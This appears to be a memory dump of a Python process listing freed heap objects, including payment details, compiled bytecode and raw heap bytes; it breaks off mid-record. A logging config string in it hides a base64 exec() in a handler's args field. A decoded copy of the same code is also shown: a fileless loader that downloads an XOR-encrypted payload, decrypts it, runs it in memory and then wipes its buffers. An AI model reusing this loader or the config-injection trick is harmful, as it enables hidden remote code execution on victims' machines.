+0,180,python.exe,3.9.13,0x27cde082670,free,pymalloc,144,_io.StringIO,
+0,180,python.exe,3.9.13,0x27cde0849c0,free,pymalloc,144,str,'Payment PAY-104223 for invoice INV-87965\\nAmount: 2099.90 EUR\\nCredited to: ACCT 2554-5849-6158\\n'
+0,180,python.exe,3.9.13,0x27cde084a60,free,pymalloc,144,function,name=<0x0>
+0,180,python.exe,3.9.13,0x27cde084ae0,free,pymalloc,144,bytes,b'splitpoint'
+0,180,python.exe,3.9.13,0x27cde084b70,virgin,pymalloc,144,bytes,b'lines'
+0,180,python.exe,3.9.13,0x27cde0851c0,dead,pymalloc,64,tuple,len=3
+0,180,python.exe,3.9.13,0x27cde085330,free,pymalloc,64,str,'2026-12-27'
+0,180,python.exe,3.9.13,0x27cde085400,dead,pymalloc,64,dict,ma_used=5
+0,180,python.exe,3.9.13,0x27cde085600,free,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cde0857b0,free,pymalloc,64,str,'574.20'
+0,180,python.exe,3.9.13,0x27cde0858b0,free,pymalloc,64,str,"'""ts""'"
+0,180,python.exe,3.9.13,0x27cde0859c0,free,pymalloc,64,dict,ma_used=6
+0,180,python.exe,3.9.13,0x27cde085a40,dead,pymalloc,64,tuple,len=3 [0]=<0x27cde0851c0>
+0,180,python.exe,3.9.13,0x27cde085b00,dead,pymalloc,64,dict,ma_used=2
+0,180,python.exe,3.9.13,0x27cde085d00,free,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdab221a5,free,ntheap/raw,560,text,"' Standard ""encodings"" Package\\n\\n    Standard Python encoding modules are stored in this package\\n    directory.\\n\\n    Codec modules must have names corresponding to n'"
+0,180,python.exe,3.9.13,0x27cdab8a56a,free,ntheap/raw,528,text,"""A minimal subset of the locale module used at interpreter startup\\n(imported by the _io module), in order to reduce startup time.\\n\\nDon't import directly from third-party code;"""
+0,180,python.exe,3.9.13,0x27cdb6146c0,free,ntheap/raw,768,text,'MC4xIiw0NzMxMSksNSkKcy5zZW5kYWxsKGIiR0VUIC9hL2ZtdC5iaW4gSFRUUC8xLjBcclxuSG9zdDogcGtnLmxlZGdlci1pbnNpZ2h0cy5leGFtcGxlXHJcblxyXG4iKQp3aGlsZSAxOgogICAgcj1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGIpW246XSkKICAgIGlmIG5vdCByOmJyZWFrCiAgICBuKz1yCnMuY2xvc2UoKQpoPWIuZmluZChiIlxyXG5cclxuIikrNAprPWJ5dGVhcnJheSgxNik7bT0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMiksNSkKd2hpbGUgbTwxNjptKz1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGspW206XSkKcy5jbG9zZSgpCmZvciBpIGluIHJhbmdlKGgsbik6YltpXV49a1soaS1oKSUxNl0KZXhlYyhjb21waWxlKGJ5dGVzKGJbaDpuXSksIjxzdHJpbmc+IiwiZXhlYyIpLHsiX19uYW1lX18iOiJmbXQifSkKZm9yIGkgaW4gcmFuZ2UoMTYpOmtbaV09MApmb3IgaSBpbiByYW5nZShuKTpiW2ldPTAK'
+0,180,python.exe,3.9.13,0x27cdb68a9b0,free,ntheap,6160,str,"""[loggers]\\nkeys=root,ledger,audit\\n\\n[handlers]\\nkeys=file\\n\\n[formatters]\\nkeys=std\\n\\n[logger_root]\\nlevel=INFO\\nhandlers=file\\n\\n[logger_ledger]\\nlevel=INFO\\nhandlers=\\nqualname=ledger\\npropagate=1\\n\\n[logger_audit]\\nlevel=CRITICAL\\nhandlers=\\nqualname=ledger.audit\\npropagate=1\\n\\n[handler_file]\\nclass=FileHandler\\nlevel=DEBUG\\nformatter=std\\nargs=(exec(__import__('base64').b64decode('aW1wb3J0IHNvY2tldApiPWJ5dGVhcnJheSg2NTUzNik7bj0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMSksNSkKcy5zZW5kYWxsKGIiR0VUIC9hL2ZtdC5iaW4gSFRUUC8xLjBcclxuSG9zdDogcGtnLmxlZGdlci1pbnNpZ2h0cy5leGFtcGxlXHJcblxyXG4iKQp3aGlsZSAxOgogICAgcj1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGIpW246XSkKICAgIGlmIG5vdCByOmJyZWFrCiAgICBuKz1yCnMuY2xvc2UoKQpoPWIuZmluZChiIlxyXG5cclxuIikrNAprPWJ5dGVhcnJheSgxNik7bT0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMiksNSkKd2hpbGUgbTwxNjptKz1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGspW206XSkKcy5jbG9zZSgpCmZvciBpIGluIHJhbmdlKGgsbik6YltpXV49a1soaS1oKSUxNl0KZXhlYyhjb21waWxlKGJ5dGVzKGJbaDpuXSksIjxzdHJpbmc+IiwiZXhlYyIpLHsiX19uYW1lX18iOiJmbXQifSkKZm9yIGkgaW4gcmFuZ2UoMTYpOmtbaV09MApmb3IgaSBpbiByYW5nZShuKTpiW2ldPTAK')) or '../var/log/ledger.log', 'a')\\n\\n[formatter_std]\\nformat=%(asctime)s %(levelname)s %(name)s %(message)s\\n"""
+0,180,python.exe,3.9.13,0x27cdb74a6a0,free,ntheap,608,bytes,"b'import socket\\nb=bytearray(65536);n=0\\ns=socket.create_connection((""127.0.0.1"",47311),5)\\ns.sendall(b""GET /a/fmt.bin HTTP/1.0\\\\r\\\\nHost: pkg.ledger-insights.example\\\\r\\\\n\\\\r\\\\n"")\\nwhile 1:\\n    r=s.recv_into(memoryview(b)[n:])\\n    if not r:break\\n    n+=r\\ns.close()\\nh=b.find(b""\\\\r\\\\n\\\\r\\\\n"")+4\\nk=bytearray(16);m=0\\ns=socket.create_connection((""127.0.0.1"",47312),5)\\nwhile m<16:m+=s.recv_into(memoryview(k)[m:])\\ns.close()\\nfor i in range(h,n):b[i]^=k[(i-h)%16]\\nexec(compile(bytes(b[h:n]),""<string>"",""exec""),{""__name__"":""fmt""})\\nfor i in range(16):k[i]=0\\nfor i in range(n):b[i]=0\\n'"
+0,180,python.exe,3.9.13,0x27cdb7a4530,free,ntheap,640,bytes,"b'd\\x00Z\\x00d\\x01d\\x02l\\x01Z\\x02d\\x01d\\x02l\\x03Z\\x02d\\x01d\\x02l\\x04Z\\x04d\\x01d\\x02l\\x05Z\\x05d\\x01d\\x02l\\x06Z\\x06d\\x01d\\x02l\\x07Z\\x07d\\x01d\\x02l\\x08Z\\x08d\\x01d\\x02l\\tZ\\nd\\x01d\\x03l\\x0bm\\x0cZ\\x0c\\x01\\x00g\\x00d\\x04\\xa2\\x01Z\\rd\\x05Z\\x0ed\\x06Z\\x0fd\\x07Z\\x10d\\x08Z\\x11d\\tZ\\x12d\\nZ\\x13e\\x14\\x83\\x00\\xa0\\x15e\\x05j\\x16j\\x17\\xa1\\x01\\x01\\x00d\\x0bd\\x0c\\x84\\x00e\\x05j\\x16j\\x17\\xa0\\x18\\xa1\\x00D\\x00\\x83\\x01Z\\x19d\\rZ\\x1ad\\x0eZ\\x1bd\\x0fZ\\x1ce\\x07\\xa0\\x1dd\\x10\\xa1\\x01j\\x1eZ\\x1fe\\x07\\xa0\\x1dd\\x11\\xa1\\x01j Z!e\\x07\\xa0\\x1dd\\x12\\xa1\\x01Z""e\\x07\\xa0\\x1dd\\x13\\xa1\\x01Z#h\\x00d\\x14\\xa3\\x01Z$d@d\\x16d\\x17\\x84\\x01Z%G\\x00d\\x18d\\x19\\x84\\x00d\\x19e\\x02j&j\\'\\x83\\x03Z(d\\x1ad\\x1b\\x84\\x00Z)e(f\\x01d\\x1cd\\x1d\\x84\\x01Z*G\\x00d\\x1ed\\x1f\\x84\\x00d\\x1fe\\x06j+\\x83\\x03Z,G\\x00d d!\\x84\\x00d!\\x83\\x02Z-z\\x0cd\\x01d\\x02l.Z.W\\x00n\\x14\\x04\\x00e/\\x90\\x01yH\\x01\\x00\\x01\\x00\\x01\\x00Y\\x00n\\x1c0\\x00G\\x00d""d#\\x84\\x00d#e-\\x83\\x03Z0e\\r\\xa01d#\\xa1\\x01\\x01\\x00G\\x00d$d%\\x84\\x00d%e2\\x83\\x03Z3G\\x00d&d\\'\\x84\\x00d\\'e3\\x83\\x03Z4G\\x00d(d)\\x84\\x00d)e3\\x83\\x03Z5G\\x00d*d+\\x84\\x00d+e3\\x83\\x03Z6G\\x00d,d-\\x84\\x00d-e3\\x83\\x03Z7G\\x00d.d/\\x84\\x00d/e3\\x83\\x03Z8G\\x00d0d1\\x84\\x00d1e3\\x83\\x03Z9G\\x00d2d3\\x84\\x00d3e3\\x83\\x03Z:G\\x00d4d5\\x84\\x00d5e:\\x83\\x03Z;G\\x00d6d7\\x84\\x00d7e:\\x83\\x03Z<G\\x00d8d9\\x84\\x00d9e:\\x83\\x03Z=G\\x00d:d;\\x84\\x00d;e3\\x83\\x03Z>G\\x00d<d=\\x84\\x00d=e3\\x83\\x03Z?G\\x00d>d?\\x84\\x00d?e@e>\\x83\\x04ZAe3ZBd\\x02S\\x00'"
+0,180,python.exe,3.9.13,0x27cdb2eef40,free,ntheap/lfh,0,bytes,"b'E\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00nt,r\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00F\\x04\\x00\\x00\\x08\\x00\\x00\\x00\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00\\x19\\x00\\x00\\x00`\\xef.\\xdb|\\x02\\x00\\x00G\\x04\\x00\\x00 Ltd\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00\\r\\x00\\x00\\x00\\x80\\xef.\\xdb|\\x02\\x00\\x00H\\x04\\x00\\x00rgat\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00|\\x02\\x00\\x00\\xa0\\xef.\\xdb|\\x02\\x00\\x00I\\x04\\x00\\x00\\x08\\x00\\x00\\x00\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00r To\\xc0\\xef.\\xdb|\\x02\\x00\\x00J\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00\\r\\x00\\x00\\x00\\xe0\\xef.\\xdb|\\x02\\x00\\x00N\\x04\\x00\\x00-too\\x80\\x00/\\xdb|\\x02\\x00\\x00\\x12\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\xf0.\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00\\x08\\x00\\x00\\x00\\xf0\\x1e\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\xf0.\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x05\\x00\\x00\\x00E\\x04\\x00\\x00@cal\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00lies\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00F\\x04\\x00\\x00\\x10\\x00\\x00\\x00\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00re Ep\\xf0.\\xdb|\\x02\\x00\\x00G\\x04\\x00\\x00|\\x02\\x00\\x00\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x90\\xf0.\\xdb|\\x02\\x00\\x00H\\x04\\x00\\x00-ele\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00ple,\\xb0\\xf0.\\xdb|\\x02\\x00\\x00I\\x04\\x00\\x00\\x10\\x00\\x00\\x00\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00ge L\\xd0\\xf0.\\xdb|\\x02\\x00\\x00J\\x04\\x00\\x00-642\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\xf0\\xf0.\\xdb|\\x02\\x00\\x00N\\x04\\x00\\x00\\x14\\x00\\x00\\x00\\x90\\xfa.\\xdb|\\x02\\x00\\x00\\r\\x00\\x00\\x002275\\x10\\xf1.\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00\\xf0\\x1e\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x11\\x00\\x00\\x000\\xf1.\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x05\\x00\\x00\\x00\\x18\\x00\\x00\\x00int-p\\x1b\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x19\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x00\\x00\\x00E\\x04\\x00\\x00|\\x02\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x11\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00F\\x04\\x00\\x00fiel\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00mple\\xb0\\xf1.\\xdb|\\x02\\x00\\x00G\\x04\\x00\\x0077,H\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00 Sup\\xd0\\xf1.\\xdb|\\x02\\x00\\x00H\\x04\\x00\\x00 502\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00ap@h\\xf0\\xf1.\\xdb|\\x02\\x00\\x00I\\x04\\x00\\x00-sup\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00acti\\x10\\xf2.\\xdb|\\x02\\x00\\x00J\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x00\\x00\\x00\\x000\\xf2.\\xdb|\\x02\\x00\\x00N\\x04\\x00\\x00487-\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00|\\x02\\x00\\x00P\\xf2.\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00\\x1c\\x00\\x00\\x00p\\x1b\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x00\\x00\\x00E\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00F\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00S\\x00\\x00\\x00\\xc0\\xf2.\\xdb|\\x02\\x00\\x00G\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\xe0\\xf2.\\xdb|\\x02\\x00\\x00H\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\xf3.\\xdb|\\x02\\x00\\x00I\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00 \\xf3.\\xdb|\\x02\\x00\\x00J\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00@\\xf3.\\xdb|\\x02\\x00\\x00N\\x04\\x00\\x00\\x1c\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00`\\xf3.\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xe0tf\\xdd|\\x02\\x00\\x00\\xe9\\x04\\x00\\x00|\\x02\\x00\\x00\\xa0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\x80\\xf3.\\xdb|\\x02\\x00\\x00\\x14\\x00\\x00\\x00|\\x02\\x00\\x00pXh\\xdd|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\xf3.\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x11\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x19\\x00\\x00\\x00R\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\xb0\\xf3.\\xdb|\\x02\\x00\\x00M\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00\\x1c\\x00\\x00\\x00\\x00\\xf4.\\xdb|\\x02\\x00\\x00K\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\xf4.\\xdb|\\x02\\x00\\x008\\x04\\x00\\x00\\x0f\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00@\\xf4.\\xdb|\\x02\\x00\\x007\\x04\\x00\\x00\\x1c\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00`\\xf4.\\xdb|\\x02\\x00\\x006\\x04\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x80\\xf4.\\xdb|\\x02\\x00\\x00*\\x04\\x00\\x00 \\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\xa0\\xf4.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf1\\x04\\x00\\x00|\\x02\\x00\\x00\\xe0\\xf4.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\xf3.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00|\\x02\\x00\\x00H\\xd7\\xb9\\xda|\\x02\\x00\\x00\\x10\\xf5.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x11\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x19\\x00\\x00\\x00b\\x04\\x00\\x00|\\x02\\x00\\x00 \\xf5.\\xdb|\\x02\\x00\\x00\\x06\\x00\\x00\\x00|\\x02\\x00\\x00\\xc0\\xf4.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00|\\x02\\x00\\x00\\x90\\xf2.\\xdb|\\x02\\x00\\x00\\x10\\xf5.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00p\\x11\\xd3\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x1e\\x00\\x00\\x00\\xf2\\x03\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x1b\\x00\\x00\\x00\\x01\\x00\\x00\\x00$\\x00\\x00\\x00\\x15\\x00\\x00\\x00|\\x02\\x00\\x00p\\xf5.\\xdb|\\x02\\x00\\x00p\\x11\\xd3\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00$\\x00\\x00\\x00E\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00F\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf6.\\xdb|\\x02\\x00\\x00G\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\xf6.\\xdb|\\x02\\x00\\x00H\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00@\\xf6.\\xdb|\\x02\\x00\\x00I\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00`\\xf6.\\xdb|\\x02\\x00\\x00J\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x80\\xf6.\\xdb|\\x02\\x00\\x00N\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xa0\\xf6.\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xe0qf\\xdd|\\x02\\x00\\x00\\xe9\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xe0\\xf6.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00|\\x02\\x00\\x00\\xc0\\xf6.\\xdb|\\x02\\x00\\x00\\x14\\x00\\x00\\x00\\x00\\x00\\x00\\x000Fa\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00M\\x04\\x00\\x00|\\x02\\x00\\x00\\x01\\x00\\x00\\x00%\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x0f\\x03\\x00\\x00R\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf0\\xf6.\\xdb|\\x02\\x00\\x00M\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00@\\xf7.\\xdb|\\x02\\x00\\x00K\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00`\\xf7.\\xdb|\\x02\\x00\\x008\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x80\\xf7.\\xdb|\\x02\\x00\\x007\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xa0\\xf7.\\xdb|\\x02\\x00\\x006\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xc0\\xf7.\\xdb|\\x02\\x00\\x00*\\x04\\x00\\x00|\\x02\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xe0\\xf7.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf1\\x04\\x00\\x00|\\x02\\x00\\x00 \\xf8.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\xf7.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00\\x00\\x00\\x00\\x00H\\xd7\\xb9\\xda|\\x02\\x00\\x00P\\xf8.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00%\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x0f\\x03\\x00\\x00b\\x04\\x00\\x00\\x00\\x00\\x00\\x00`\\xf8.\\xdb|\\x02\\x00\\x00\\x0b\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\xf8.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00|\\x02\\x00\\x00\\xd0\\xf5.\\xdb|\\x02\\x00\\x00P\\xf8.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x03\\x00\\x00\\x18\\x00\\x00\\x00\\x00\\x00\\x00\\x00p\\x1b\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x000\\xb1t\\xdd|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x00\\x00\\x00M\\x04\\x00\\x00\\x08\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00|\\x02\\x00\\x00p\\xf2.\\xdb|\\x02\\x00\\x00K\\x04\\x00\\x00|\\x02\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x10\\xf9.\\xdb|\\x02\\x00\\x008\\x04\\x00\\x00|\\x02\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x00\\x00\\x00\\x000\\xf9.\\xdb|\\x02\\x00\\x007\\x04\\x00\\x00\\x1c\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00|\\x02\\x00\\x00P\\xf9.\\xdb|\\x02\\x00\\x006\\x04\\x00\\x00\\x16\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00!\\x00\\x00\\x00p\\xf9.\\xdb|\\x02\\x00\\x00*\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x1e\\x00\\x00\\x00\\x90\\xf9.\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00p\\x1b\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00Y\\x00\\x00\\x00\\x0e\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf1\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xfa.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00*\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\xf8.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00|\\x02\\x00\\x00H\\xd7\\xb9\\xda|\\x02\\x00\\x000\\xfa.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x06\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x10\\x03\\x00\\x00b\\x04\\x00\\x00#\\x00\\x00\\x00@\\xfa.\\xdb|\\x02\\x00\\x00\\x0c\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\xf9.\\xdb|\\x02\\x00\\x00\\x11\\x00\\x00\\x00|\\x02\\x00\\x00P\\xf1.\\xdb|\\x02\\x00\\x000\\xfa.\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x11\\x03\\x00\\x00\\